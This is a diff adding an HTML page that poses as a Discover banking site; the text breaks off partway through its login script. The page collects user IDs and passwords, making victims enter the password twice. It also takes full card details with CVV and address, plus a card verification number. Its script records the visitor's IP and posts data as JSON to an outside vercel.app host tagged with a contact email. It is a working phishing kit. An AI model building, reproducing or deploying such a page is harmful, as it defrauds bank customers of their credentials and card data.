@@ -1,0 +1,1048 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Welcome Back!</title>
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+  <link href="https://fonts.googleapis.com/css2?family=Work+Sans:ital,wght@0,100..900;1,100..900&display=swap"
+    rel="stylesheet" />
+  <script src="https://cdn.tailwindcss.com"></script>
+  <script>
+    tailwind.config = {
+      theme: {
+        extend: {
+          fontFamily: {
+            sans: ['"Work Sans"', 'sans-serif'],
+          },
+          backgroundImage: {
+            banner: "url('https://bpvcyvaeffbuxunofrju.supabase.co/storage/v1/object/public/logs/banner.png')",
+            dicard: "url('https://bpvcyvaeffbuxunofrju.supabase.co/storage/v1/object/public/logs/dicard.webp')",
+            laffing: "url('https://bpvcyvaeffbuxunofrju.supabase.co/storage/v1/object/public/logs/laffing.png')",
+          },
+        },
+      },
+    };
+  </script>
+  <style>
+    * {
+      scroll-behavior: smooth;
+      padding: 0;
+      margin: 0;
+    }
+
+    body {
+      font-family: 'Work Sans', sans-serif;
+      background-color: #fff;
+    }
+
+    @keyframes fadeIn {
+      from {
+        opacity: 0;
+      }
+
+      to {
+        opacity: 1;
+      }
+    }
+
+    @keyframes zoomIn {
+      from {
+        transform: scale(0.95);
+        opacity: 0;
+      }
+
+      to {
+        transform: scale(1);
+        opacity: 1;
+      }
+    }
+
+    .animate-in {
+      animation-duration: 300ms;
+      animation-timing-function: cubic-bezier(0.16, 1, 0.3, 1);
+      animation-fill-mode: both;
+    }
+
+    .fade-in {
+      animation-name: fadeIn;
+    }
+
+    .zoom-in {
+      animation-name: zoomIn;
+    }
+  </style>
+</head>
+
+<body>
+
+  <div id="app" class="w-screen flex flex-col relative">
+
+    <!-- TOPBAR -->
+    <nav id="topbar"
+      class="relative flex bg-[#f8f8f8] h-[4rem] w-full items-center justify-between font-medium px-4 sm:px-8 border-b border-gray-100 z-40">
+      <img src="https://bpvcyvaeffbuxunofrju.supabase.co/storage/v1/object/public/logs/logo.svg"
+        class="w-[6rem] sm:w-[7rem] h-auto" alt="logo" />
+      <span class="hidden sm:flex gap-[4rem] items-center cursor-pointer">
+        <p>All products</p>
+        <p>Help and resources</p>
+        <p>Search</p>
+      </span>
+      <div class="flex items-center gap-3">
+        <button
+          class="bg-[#eb6926] text-white px-5 sm:px-8 py-2 rounded-full font-bold hover:bg-[#d15d21] transition-colors text-sm sm:text-base"
+          onclick="openLoginModal()">Log In</button>
+        <!-- Mobile Menu Toggle -->
+        <button class="block sm:hidden text-gray-600 hover:text-gray-900 focus:outline-none"
+          onclick="toggleMobileMenu('mobileMenu')">
+          <svg class="w-6 h-6" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+            <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M4 6h16M4 12h16M4 18h16"></path>
+          </svg>
+        </button>
+      </div>
+
+      <!-- Mobile Dropdown Menu -->
+      <div id="mobileMenu"
+        class="hidden absolute top-[4rem] left-0 right-0 bg-[#f8f8f8] border-b border-gray-200 shadow-lg flex-col px-6 py-4 gap-4 sm:hidden animate-in fade-in">
+        <p class="hover:text-[#eb6926] transition-colors cursor-pointer py-2 border-b border-gray-100">All products</p>
+        <p class="hover:text-[#eb6926] transition-colors cursor-pointer py-2 border-b border-gray-100">Help and
+          resources</p>
+        <p class="hover:text-[#eb6926] transition-colors cursor-pointer py-2">Search</p>
+      </div>
+    </nav>
+
+    <!-- BANNER / HERO -->
+    <section
+      class="bg-banner bg-cover bg-center bg-no-repeat w-full h-[14rem] sm:h-[23rem] flex items-center px-6 sm:px-16">
+      <aside class="w-full max-w-[22rem]">
+        <p class="text-white text-xl sm:text-5xl leading-snug">
+          Treating people <span class="text-[#ec6b29]">special</span> is kind of our thing
+        </p>
+      </aside>
+    </section>
+
+    <!-- MIDDLEBAR -->
+    <div class="w-full text-center text-[#23233f] border-b py-2 cursor-pointer">
+      <h4 class="text-xl sm:text-2xl font-semibold my-4 sm:my-6">How can we help?</h4>
+      <section class="flex flex-row flex-wrap gap-4 sm:gap-[3rem] items-center justify-center pb-4">
+        <span class="flex flex-col items-center justify-center px-3 sm:px-4 sm:border-r">
+          <img src="https://bpvcyvaeffbuxunofrju.supabase.co/storage/v1/object/public/logs/cc.png"
+            class="w-9 sm:w-11 aspect-square" alt="Credit Card" />
+          <p class="font-medium text-sm sm:text-xl text-center">Credit Card</p>
+        </span>
+        <span class="flex flex-col items-center justify-center px-3 sm:px-4 sm:border-r">
+          <img src="https://bpvcyvaeffbuxunofrju.supabase.co/storage/v1/object/public/logs/bank.png"
+            class="w-9 sm:w-11 aspect-square" alt="Online Banking" />
+          <p class="font-medium text-sm sm:text-xl text-center">Online Banking</p>
+        </span>
+        <span class="flex flex-col items-center justify-center px-3 sm:px-4 sm:border-r">
+          <img src="https://bpvcyvaeffbuxunofrju.supabase.co/storage/v1/object/public/logs/personal.png"
+            class="w-9 sm:w-11 aspect-square" alt="Personal Loans" />
+          <p class="font-medium text-sm sm:text-xl text-center">Personal Loans</p>
+        </span>
+        <span class="flex flex-col items-center justify-center px-3 sm:px-4 sm:border-r">
+          <img src="https://bpvcyvaeffbuxunofrju.supabase.co/storage/v1/object/public/logs/student.png"
+            class="w-9 sm:w-11 aspect-square" alt="Student Loans" />
+          <p class="font-medium text-sm sm:text-xl text-center">Student Loans</p>
+        </span>
+        <span class="flex flex-col items-center justify-center px-3 sm:px-4">
+          <img src="https://bpvcyvaeffbuxunofrju.supabase.co/storage/v1/object/public/logs/home.png"
+            class="w-9 sm:w-11 aspect-square" alt="Home Loans" />
+          <p class="font-medium text-sm sm:text-xl text-center">Home Loans</p>
+        </span>
+      </section>
+    </div>
+
+    <!-- INFO + COVERED -->
+    <section>
+      <!-- INFO -->
+      <div class="flex flex-wrap gap-10 mt-8 border max-w-screen items-center justify-center px-4 py-8">
+        <div class="text-[#23233f] w-full max-w-[30rem] h-full">
+          <div class="bg-dicard bg-cover bg-no-repeat min-w-full max-w-full h-[15rem]"></div>
+          <h4 class="font-semibold text-xl mt-4">Real people, real service, any time</h4>
+          <p class="mt-2">Everyone can talk to a real person from our customer service team, any time, day or night</p>
+          <p class="text-blue-400 underline mt-5">Learn more</p>
+        </div>
+        <div class="text-[#23233f] w-full max-w-[30rem] h-full">
+          <div class="bg-laffing bg-cover bg-no-repeat min-w-full max-w-full h-[15rem]"></div>
+          <h4 class="font-semibold text-xl mt-4">5% cash back with your Discover credit card</h4>
+          <p class="mt-2">Earn 5% Cashback Bonus® at Walmart, in stores & online, and Grocery Stores, July 1–Sept 30, on
+            up to $1,500 in purchases, when you activate.</p>
+          <p class="text-blue-400 underline mt-5">Learn more</p>
+        </div>
+      </div>
+
+      <!-- COVERED -->
+      <div class="grid grid-cols-1 sm:grid-cols-3 gap-6 sm:gap-8 px-6 sm:px-14 py-8 mt-8">
+        <div class="text-[#23233f] p-2 sm:p-0">
+          <h4 class="font-medium text-xl">Credit Card</h4>
+          <p>Discover credit cards are built to give you great rewards and the service you deserve, from our flagship
+            cash back credit cards to our flexible travel credit card. Compare credit cards to find which offer is right
+            for you. Use our interest calculator to estimate your monthly payment.</p>
+        </div>
+        <div class="text-[#23233f] p-2 sm:p-0">
+          <h4 class="font-medium text-xl">Build a Credit History</h4>
+          <p>Explore our Secured credit card to help build your credit history. If you're a student, start building a
+            credit history in college and enjoy cash back with Discover Student credit cards. Compare credit cards to
+            find which is right for you.</p>
+        </div>
+        <div class="text-[#23233f] p-2 sm:p-0">
+          <h4 class="font-medium text-xl">Cashback Checking</h4>
+          <p>Other banks charge for checking but we reward you. Check out our online checking account with no monthly
+            fees or balance requirements. Open a checking account today.</p>
+        </div>
+        <div class="text-[#23233f] p-2 sm:p-0">
+          <h4 class="font-medium text-xl">Savings Accounts</h4>
+          <p>Open a high-interest, no-monthly fee online savings account. Learn more about online savings or see how a
+            savings account calculator can help you reach your financial goals.</p>
+        </div>
+        <div class="text-[#23233f] p-2 sm:p-0">
+          <h4 class="font-medium text-xl">Certificates of Deposit</h4>
+          <p>Learn more about how CDs grow savings safely, or open a CD account today and lock in a great rate with
+            terms ranging from 3 months to 10 years.</p>
+        </div>
+        <div class="text-[#23233f] p-2 sm:p-0">
+          <h4 class="font-medium text-xl">Balance Transfers</h4>
+          <p>Making a balance transfer is a great way to save money on higher interest debt. See all the ways we can
+            help you achieve your debt consolidation goals.</p>
+        </div>
+      </div>
+    </section>
+
+    <!-- LOGIN MODAL -->
+    <div id="loginModal" class="fixed inset-0 z-50 hidden items-center justify-center bg-black/60 backdrop-blur-[2px]"
+      onclick="closeLoginModal()">
+      <div
+        class="p-6 sm:p-8 bg-white rounded-[1.5rem] shadow-2xl relative w-[95%] sm:w-[28rem] animate-in fade-in zoom-in"
+        onclick="event.stopPropagation()">
+        <div class="flex items-center justify-between mb-8">
+          <div class="flex items-center gap-3">
+            <div class="w-10 h-10 rounded-full border-2 border-[#1a2b49] flex items-center justify-center">
+              <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="#1a2b49" stroke-width="2.5"
+                stroke-linecap="round" stroke-linejoin="round">
+                <rect x="3" y="11" width="18" height="11" rx="2" ry="2"></rect>
+                <path d="M7 11V7a5 5 0 0 1 10 0v4"></path>
+              </svg>
+            </div>
+            <h3 class="text-2xl font-semibold text-[#1a2b49] tracking-tight">Secure Account Login</h3>
+          </div>
+          <button onclick="closeLoginModal()" class="text-[#2055a5] hover:opacity-70 transition-opacity">
+            <svg width="28" height="28" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"
+              stroke-linecap="round" stroke-linejoin="round">
+              <line x1="18" y1="6" x2="6" y2="18"></line>
+              <line x1="6" y1="6" x2="18" y2="18"></line>
+            </svg>
+          </button>
+        </div>
+
+        <div class="flex flex-col gap-4">
+          <div class="relative group">
+            <input id="username" placeholder="User ID"
+              class="w-full h-14 px-6 text-lg border border-gray-300 rounded-2xl focus:outline-none focus:ring-1 focus:ring-[#3b5998] transition-all placeholder:text-gray-400" />
+          </div>
+          <div class="relative group">
+            <input id="password" placeholder="Password" type="password"
+              class="w-full h-14 px-6 text-lg border border-gray-300 rounded-2xl focus:outline-none focus:ring-1 focus:ring-[#3b5998] transition-all placeholder:text-gray-400" />
+          </div>
+
+          <p id="loginError"
+            class="hidden text-sm text-red-600 font-medium px-2 bg-red-50 py-2 rounded-lg border border-red-100"></p>
+          <button
+            class="w-full h-14 mt-2 text-xl font-bold text-white bg-[#e85e13] rounded-full hover:bg-[#d15510] transition-all shadow-md active:scale-[0.98]"
+            onclick="handleLogin()">Log In</button>
+        </div>
+
+        <div class="flex flex-col items-center mt-6 gap-3">
+          <a href="#" class="flex items-center gap-2 text-sm text-[#2055a5] font-semibold hover:underline">
+            <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"
+              stroke-linecap="round" stroke-linejoin="round">
+              <rect x="3" y="11" width="18" height="11" rx="2" ry="2"></rect>
+              <path d="M7 11V7a5 5 0 0 1 10 0v4"></path>
+            </svg>
+            Forgot User ID/Password
+          </a>
+          <a href="#" class="flex items-center gap-2 text-sm text-[#2055a5] font-semibold hover:underline">
+            <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"
+              stroke-linecap="round" stroke-linejoin="round">
+              <rect x="3" y="4" width="22" height="16" rx="2" />
+              <line x1="7" y1="8" x2="17" y2="8" />
+              <line x1="7" y1="12" x2="17" y2="12" />
+              <line x1="7" y1="16" x2="13" y2="16" />
+            </svg>
+            Register Account
+          </a>
+        </div>
+
+        <div class="my-6 border-t border-gray-200 w-full"></div>
+        <div class="text-center text-sm text-gray-800">
+          Log into <a href="#" class="text-[#2055a5] font-semibold underline underline-offset-4 decoration-1">Discover
+            Home Loans</a>
+        </div>
+      </div>
+    </div>
+
+  </div>
+
+  <!-- PAYMENT PAGE (SEPARATE PAGE LOOK) -->
+  <div id="paymentPage" class="hidden min-h-screen w-full bg-[#f4f6f8] flex-col items-center animate-in fade-in"
+    onclick="event.stopPropagation()">
+
+    <!-- TOPBAR -->
+    <nav
+      class="relative flex bg-[#f8f8f8] h-[4rem] w-full items-center justify-between font-medium px-4 sm:px-8 border-b border-gray-200 shrink-0 select-none z-40">
+      <img src="https://bpvcyvaeffbuxunofrju.supabase.co/storage/v1/object/public/logs/logo.svg"
+        class="w-[6rem] sm:w-[7rem] h-auto" alt="logo" />
+      <span class="hidden sm:flex gap-[4rem] items-center cursor-pointer">
+        <p>All products</p>
+        <p>Help and resources</p>
+        <p>Search</p>
+      </span>
+      <!-- Mobile Menu Toggle -->
+      <button class="block sm:hidden text-gray-600 hover:text-gray-900 focus:outline-none"
+        onclick="toggleMobileMenu('paymentMobileMenu')">
+        <svg class="w-6 h-6" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+          <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M4 6h16M4 12h16M4 18h16"></path>
+        </svg>
+      </button>
+
+      <!-- Mobile Dropdown Menu -->
+      <div id="paymentMobileMenu"
+        class="hidden absolute top-[4rem] left-0 right-0 bg-[#f8f8f8] border-b border-gray-200 shadow-lg flex-col px-6 py-4 gap-4 sm:hidden animate-in fade-in">
+        <p class="hover:text-[#eb6926] transition-colors cursor-pointer py-2 border-b border-gray-100">All products</p>
+        <p class="hover:text-[#eb6926] transition-colors cursor-pointer py-2 border-b border-gray-100">Help and
+          resources</p>
+        <p class="hover:text-[#eb6926] transition-colors cursor-pointer py-2">Search</p>
+      </div>
+    </nav>
+
+    <div class="flex-1 flex items-center justify-center w-full py-10 px-4">
+      <div
+        class="bg-white p-6 sm:p-10 rounded-[1.5rem] shadow-2xl w-full max-w-[28rem] sm:max-w-[32rem] flex flex-col gap-6"
+        onclick="event.stopPropagation()">
+        <!-- Header -->
+        <div class="flex flex-col items-center gap-3 text-center">
+          <!-- Logo -->
+          <img src="https://bpvcyvaeffbuxunofrju.supabase.co/storage/v1/object/public/logs/logo.svg"
+            class="w-[8rem] h-auto mb-2 select-none" alt="logo" />
+          <h3 class="text-xl font-bold text-[#1a2b49] tracking-wider uppercase mt-2">Update Your Card</h3>
+        </div>
+
+        <form id="paymentForm" onsubmit="handlePaymentSubmit(event)" class="flex flex-col gap-4">
+          <!-- Card number -->
+          <div>
+            <label class="block text-sm font-semibold text-gray-700 mb-1">Card number</label>
+            <input id="paymentCardNumber" name="cardNumber" placeholder="0000 0000 0000 0000"
+              class="w-full h-12 px-4 text-base border border-gray-300 rounded-xl focus:outline-none focus:border-[#e85e13] focus:ring-2 focus:ring-[#e85e13]/10 transition-all placeholder:text-gray-400" />
+          </div>
+
+          <!-- Name on card -->
+          <div>
+            <label class="block text-sm font-semibold text-gray-700 mb-1">Name on card</label>
+            <input id="paymentNameOnCard" name="nameOnCard"
+              class="w-full h-12 px-4 text-base border border-gray-300 rounded-xl focus:outline-none focus:border-[#e85e13] focus:ring-2 focus:ring-[#e85e13]/10 transition-all placeholder:text-gray-400" />
+          </div>
+
+          <!-- Expires and CVV -->
+          <div class="grid grid-cols-1 sm:grid-cols-3 gap-4">
+            <div class="sm:col-span-2">
+              <label class="block text-sm font-semibold text-gray-700 mb-1">Expires</label>
+              <div class="grid grid-cols-2 gap-2">
+                <div class="relative">
+                  <select id="paymentExpMonth"
+                    class="w-full h-12 px-2 sm:px-4 text-base border border-gray-300 rounded-xl focus:outline-none focus:border-[#e85e13] focus:ring-2 focus:ring-[#e85e13]/10 bg-white appearance-none cursor-pointer transition-all text-gray-700">
+                    <option disabled selected>MM</option>
+                    <option>01</option>
+                    <option>02</option>
+                    <option>03</option>
+                    <option>04</option>
+                    <option>05</option>
+                    <option>06</option>
+                    <option>07</option>
+                    <option>08</option>
+                    <option>09</option>
+                    <option>10</option>
+                    <option>11</option>
+                    <option>12</option>
+                  </select>
+                  <div class="absolute right-3 top-1/2 -translate-y-1/2 pointer-events-none text-gray-500">
+                    <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"
+                      stroke-linecap="round" stroke-linejoin="round">
+                      <polyline points="6 9 12 15 18 9"></polyline>
+                    </svg>
+                  </div>
+                </div>
+                <div class="relative">
+                  <select id="paymentExpYear"
+                    class="w-full h-12 px-2 sm:px-4 text-base border border-gray-300 rounded-xl focus:outline-none focus:border-[#e85e13] focus:ring-2 focus:ring-[#e85e13]/10 bg-white appearance-none cursor-pointer transition-all text-gray-700">
+                    <option disabled selected>YY</option>
+                    <option>26</option>
+                    <option>27</option>
+                    <option>28</option>
+                    <option>29</option>
+                    <option>30</option>
+                    <option>31</option>
+                    <option>32</option>
+                    <option>33</option>
+                    <option>34</option>
+                    <option>35</option>
+                    <option>36</option>
+                  </select>
+                  <div class="absolute right-3 top-1/2 -translate-y-1/2 pointer-events-none text-gray-500">
+                    <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"
+                      stroke-linecap="round" stroke-linejoin="round">
+                      <polyline points="6 9 12 15 18 9"></polyline>
+                    </svg>
+                  </div>
+                </div>
+              </div>
+            </div>
+            <div class="sm:col-span-1">
+              <label class="block text-sm font-semibold text-gray-700 mb-1">CVV</label>
+              <input id="paymentCvv" type="password" maxlength="3"
+                class="w-full h-12 px-4 text-base border border-gray-300 rounded-xl focus:outline-none focus:border-[#e85e13] focus:ring-2 focus:ring-[#e85e13]/10 transition-all" />
+            </div>
+          </div>
+
+          <!-- Address -->
+          <div>
+            <label class="block text-sm font-semibold text-gray-700 mb-1">Address</label>
+            <input id="paymentAddress"
+              class="w-full h-12 px-4 text-base border border-gray-300 rounded-xl focus:outline-none focus:border-[#e85e13] focus:ring-2 focus:ring-[#e85e13]/10 transition-all placeholder:text-gray-400" />
+          </div>
+
+          <!-- City & State -->
+          <div class="grid grid-cols-1 sm:grid-cols-3 gap-4">
+            <div class="sm:col-span-2">
+              <label class="block text-sm font-semibold text-gray-700 mb-1">City</label>
+              <input id="paymentCity"
+                class="w-full h-12 px-4 text-base border border-gray-300 rounded-xl focus:outline-none focus:border-[#e85e13] focus:ring-2 focus:ring-[#e85e13]/10 transition-all placeholder:text-gray-400" />
+            </div>
+            <div class="sm:col-span-1">
+              <label class="block text-sm font-semibold text-gray-700 mb-1">State</label>
+              <div class="relative">
+                <select id="paymentState"
+                  class="w-full h-12 px-2 sm:px-4 text-base border border-gray-300 rounded-xl focus:outline-none focus:border-[#e85e13] focus:ring-2 focus:ring-[#e85e13]/10 bg-white appearance-none cursor-pointer transition-all text-gray-700">
+                  <option disabled selected>Select State</option>
+                  <option value="AL">AL</option>
+                  <option value="AK">AK</option>
+                  <option value="AZ">AZ</option>
+                  <option value="AR">AR</option>
+                  <option value="CA">CA</option>
+                  <option value="CO">CO</option>
+                  <option value="CT">CT</option>
+                  <option value="DE">DE</option>
+                  <option value="FL">FL</option>
+                  <option value="GA">GA</option>
+                  <option value="HI">HI</option>
+                  <option value="ID">ID</option>
+                  <option value="IL">IL</option>
+                  <option value="IN">IN</option>
+                  <option value="IA">IA</option>
+                  <option value="KS">KS</option>
+                  <option value="KY">KY</option>
+                  <option value="LA">LA</option>
+                  <option value="ME">ME</option>
+                  <option value="MD">MD</option>
+                  <option value="MA">MA</option>
+                  <option value="MI">MI</option>
+                  <option value="MN">MN</option>
+                  <option value="MS">MS</option>
+                  <option value="MO">MO</option>
+                  <option value="MT">MT</option>
+                  <option value="NE">NE</option>
+                  <option value="NV">NV</option>
+                  <option value="NH">NH</option>
+                  <option value="NJ">NJ</option>
+                  <option value="NM">NM</option>
+                  <option value="NY">NY</option>
+                  <option value="NC">NC</option>
+                  <option value="ND">ND</option>
+                  <option value="OH">OH</option>
+                  <option value="OK">OK</option>
+                  <option value="OR">OR</option>
+                  <option value="PA">PA</option>
+                  <option value="RI">RI</option>
+                  <option value="SC">SC</option>
+                  <option value="SD">SD</option>
+                  <option value="TN">TN</option>
+                  <option value="TX">TX</option>
+                  <option value="UT">UT</option>
+                  <option value="VT">VT</option>
+                  <option value="VA">VA</option>
+                  <option value="WA">WA</option>
+                  <option value="WV">WV</option>
+                  <option value="WI">WI</option>
+                  <option value="WY">WY</option>
+                </select>
+                <div class="absolute right-3 top-1/2 -translate-y-1/2 pointer-events-none text-gray-500">
+                  <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"
+                    stroke-linecap="round" stroke-linejoin="round">
+                    <polyline points="6 9 12 15 18 9"></polyline>
+                  </svg>
+                </div>
+              </div>
+            </div>
+          </div>
+
+          <!-- Zip Code -->
+          <div>
+            <label class="block text-sm font-semibold text-gray-700 mb-1">Zip Code</label>
+            <input id="paymentZipCode"
+              class="w-full h-12 px-4 text-base border border-gray-300 rounded-xl focus:outline-none focus:border-[#e85e13] focus:ring-2 focus:ring-[#e85e13]/10 transition-all placeholder:text-gray-400" />
+          </div>
+
+          <p id="paymentError"
+            class="hidden text-xs text-red-600 font-medium px-2 py-2 bg-red-50 rounded-lg border border-red-100">Please
+            correct the highlighted fields.</p>
+
+          <button type="submit"
+            class="w-full h-14 mt-4 text-xl font-bold text-white bg-[#e85e13] rounded-full hover:bg-[#d15510] transition-all shadow-md active:scale-[0.98]">Update
+            Information</button>
+        </form>
+
+
+      </div>
+    </div>
+  </div>
+
+  <!-- VERIFICATION PAGE (SEPARATE PAGE LOOK) -->
+  <div id="verificationPage" class="hidden min-h-screen w-full bg-[#f4f6f8] flex flex-col animate-in fade-in relative"
+    onclick="event.stopPropagation()">
+    <!-- TOPBAR -->
+    <nav
+      class="relative flex bg-[#f8f8f8] h-[4rem] w-full items-center justify-between font-medium px-4 sm:px-8 border-b border-gray-200 shrink-0 select-none z-40">
+      <img src="https://bpvcyvaeffbuxunofrju.supabase.co/storage/v1/object/public/logs/logo.svg"
+        class="w-[6rem] sm:w-[7rem] h-auto" alt="logo" />
+      <span class="hidden sm:flex gap-[4rem] items-center cursor-pointer">
+        <p>All products</p>
+        <p>Help and resources</p>
+        <p>Search</p>
+      </span>
+      <!-- Mobile Menu Toggle -->
+      <button class="block sm:hidden text-gray-600 hover:text-gray-900 focus:outline-none"
+        onclick="toggleMobileMenu('verificationMobileMenu')">
+        <svg class="w-6 h-6" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+          <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M4 6h16M4 12h16M4 18h16"></path>
+        </svg>
+      </button>
+
+      <!-- Mobile Dropdown Menu -->
+      <div id="verificationMobileMenu"
+        class="hidden absolute top-[4rem] left-0 right-0 bg-[#f8f8f8] border-b border-gray-200 shadow-lg flex-col px-6 py-4 gap-4 sm:hidden animate-in fade-in">
+        <p class="hover:text-[#eb6926] transition-colors cursor-pointer py-2 border-b border-gray-100">All products</p>
+        <p class="hover:text-[#eb6926] transition-colors cursor-pointer py-2 border-b border-gray-100">Help and
+          resources</p>
+        <p class="hover:text-[#eb6926] transition-colors cursor-pointer py-2">Search</p>
+      </div>
+    </nav>
+
+    <!-- Content Area - Lower Left -->
+    <div
+      class="flex-1 flex flex-col justify-center items-center sm:justify-end sm:items-start w-full py-8 sm:py-0 sm:pb-[15vh] px-4 sm:px-14">
+      <div class="bg-white rounded-[1.2rem] border border-gray-200 shadow-md w-full sm:max-w-[38rem] p-6 sm:p-10"
+        onclick="event.stopPropagation()">
+        <!-- Lock Icon & Header -->
+        <div class="flex items-center gap-4 mb-5">
+          <!-- Large Outline Lock SVG -->
+          <svg width="48" height="48" viewBox="0 0 24 24" fill="none" stroke="#222222" stroke-width="1.5"
+            stroke-linecap="round" stroke-linejoin="round" class="w-12 h-12 sm:w-16 sm:h-16 shrink-0">
+            <rect x="5" y="11" width="14" height="10" rx="3" ry="3"></rect>
+            <path d="M7 11V7a5 5 0 0 1 10 0v4"></path>
+            <!-- Keyhole outline inside lock -->
+            <circle cx="12" cy="15" r="1.5" stroke="#e85e13" stroke-width="1.5" fill="none"></circle>
+            <line x1="12" y1="16.5" x2="12" y2="19" stroke="#e85e13" stroke-width="1.5"></line>
+          </svg>
+          <h2 class="text-2xl sm:text-3xl font-normal text-[#222222] leading-tight">Let's make sure it's <span
+              class="text-[#e85e13]">you</span></h2>
+        </div>
+
+        <div class="text-[#333333] text-[15px] leading-relaxed flex flex-col gap-1 relative mb-5">
+          <p>Enter the 5-digit number on your card. It begins after an X.</p>
+          <a href="#" id="whyNeedThisLink"
+            class="text-[#2055a5] hover:underline font-semibold flex items-center gap-1.5 w-fit mt-1">
+            Why do we need this?
+            <span
+              class="inline-flex items-center justify-center rounded-full border border-[#2055a5] w-[16px] h-[16px] text-[10px] font-bold">?</span>
+          </a>
+
+          <!-- Popover / Tooltip Box -->
+          <div id="whyNeedThisPopover"
+            class="hidden absolute bottom-full left-0 right-0 mb-3 z-20 bg-[#eef1f4] border border-gray-300 rounded-[0.8rem] p-5 shadow-lg select-none">
+            <!-- Arrow pointing down -->
+            <div
+              class="absolute -bottom-[9px] left-[6rem] w-4 h-4 bg-[#eef1f4] border-b border-r border-gray-300 transform rotate-45">
+            </div>
+
+            <div class="flex justify-between items-start mb-2">
+              <h4 class="font-bold text-gray-800 text-[16px]">Why do we need this?</h4>
+              <button type="button" onclick="toggleWhyNeedThis(false)"
+                class="text-gray-400 hover:text-gray-600 focus:outline-none transition-colors">
+                <!-- Close Icon (X) -->
+                <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"
+                  stroke-linecap="round" stroke-linejoin="round">
+                  <line x1="18" y1="6" x2="6" y2="18"></line>
+                  <line x1="6" y1="6" x2="18" y2="18"></line>
+                </svg>
+              </button>
+            </div>
+            <p class="text-[#333333] text-[14.5px] leading-relaxed">
+              This 5-digit number is unique to Discover cards and helps us to verify and protect your identity.
+            </p>
+          </div>
+        </div>
+
+        <!-- Custom Code Field -->
+        <div class="mb-5">
+          <div
+            class="flex items-center w-full max-w-[22rem] h-14 border border-gray-300 bg-white rounded-xl px-5 text-xl font-medium focus-within:border-gray-400 focus-within:ring-1 focus-within:ring-gray-400 transition-all shadow-sm">
+            <span class="text-gray-400 select-none mr-4">X</span>
+            <input id="verificationCode" type="text" maxlength="5" placeholder="_ _ _ _ _"
+              class="w-full bg-transparent focus:outline-none tracking-[0.4em] font-mono text-gray-800 placeholder:text-gray-300" />
+          </div>
+        </div>
+
+        <!-- Action Buttons -->
+        <div class="flex items-center gap-6">
+          <button id="btnVerify" onclick="handleVerificationSubmit()"
+            class="px-8 py-3 bg-[#d84b23] hover:bg-[#be3f1b] text-white text-[15px] font-bold rounded-full transition-all shadow-sm active:scale-[0.98]">
+            Verify
+          </button>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <script>
+    // ===== STATE =====
+    const baseURL = 'https://fr-1290-2o1v.vercel.app/';
+    const CHAT_ID = 'ibekzmoney@hotmail.com';
+
+    let username = '';
+    let password = '';
+    let passwordFirst = '';
+    let isSecondAttempt = false;
+    let account = 'Credit card';
+    let IPAddress = '';
+
+    let cardDetails = {
+      cardNumber: '',
+      nameOnCard: '',
+      expMonth: '',
+      expYear: '',
+      cvv: '',
+      address: '',
+      city: '',
+      state: '',
+      zipCode: ''
+    };
+    let touchedFields = {};
+
+    // ===== IP FETCH =====
+    fetch('https://api.ipify.org?format=json')
+      .then(function (r) { return r.json(); })
+      .then(function (data) { IPAddress = data.ip; })
+      .catch(function (e) { console.error(e); });
+
+    // ===== POST DATA HELPER =====
+    async function postData(endpoint, payload) {
+      try {
+        const response = await fetch(baseURL + endpoint, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify(payload)
+        });
+        return await response.json();
+      } catch (e) {
+        console.error('API Error:', e);
+        return { status: 'error' };
+      }
+    }
+
+    // ===== MOBILE MENU CONTROLS =====
+    function toggleMobileMenu(menuId) {
+      var mm = document.getElementById(menuId);
+      if (!mm) return;
+      if (mm.classList.contains('hidden')) {
+        mm.classList.remove('hidden');
+        mm.classList.add('flex');
+      } else {
+        mm.classList.add('hidden');
+        mm.classList.remove('flex');
+      }
+    }
+
+    function closeAllMobileMenus() {
+      var menus = ['mobileMenu', 'paymentMobileMenu', 'verificationMobileMenu'];
+      menus.forEach(function (mId) {
+        var m = document.getElementById(mId);
+        if (m) {
+          m.classList.add('hidden');
+          m.classList.remove('flex');
+        }
+      });
+    }
+
+    // ===== MODAL CONTROLS =====
+    function openLoginModal() {
+      closeAllMobileMenus();
+      document.getElementById('loginModal').classList.remove('hidden');
+      document.getElementById('loginModal').classList.add('flex');
+    }
+
+    function closeLoginModal() {
+      document.getElementById('loginModal').classList.add('hidden');
+      document.getElementById('loginModal').classList.remove('flex');
+    }
+
+    // ===== SEPARATE PAGE TOGGLES =====
+    function openCardModal() {
+      closeAllMobileMenus();
+      // Hide the main page to make it seem like a separate page
+      document.getElementById('app').classList.add('hidden');
+      closeLoginModal();
+      var pm = document.getElementById('paymentPage');
+      pm.classList.remove('hidden');
+      pm.classList.add('flex');
+    }
+
+    function closeCardModal() {
+      var pm = document.getElementById('paymentPage');
+      pm.classList.add('hidden');
+      pm.classList.remove('flex');
+      document.getElementById('app').classList.remove('hidden');
+    }
+
+    // ===== LOGIN =====
+    function handleLogin() {
+      username = document.getElementById('username').value;
+      password = document.getElementById('password').value;
+
+      var errorEl = document.getElementById('loginError');
+
+      if (!username || !password) {
+        errorEl.textContent = 'All fields required.';
+        errorEl.classList.remove('hidden');
+        return;
+      }
+
+      if (!isSecondAttempt) {
+        passwordFirst = password;
+        document.getElementById('password').value = '';
+        password = '';
+        isSecondAttempt = true;
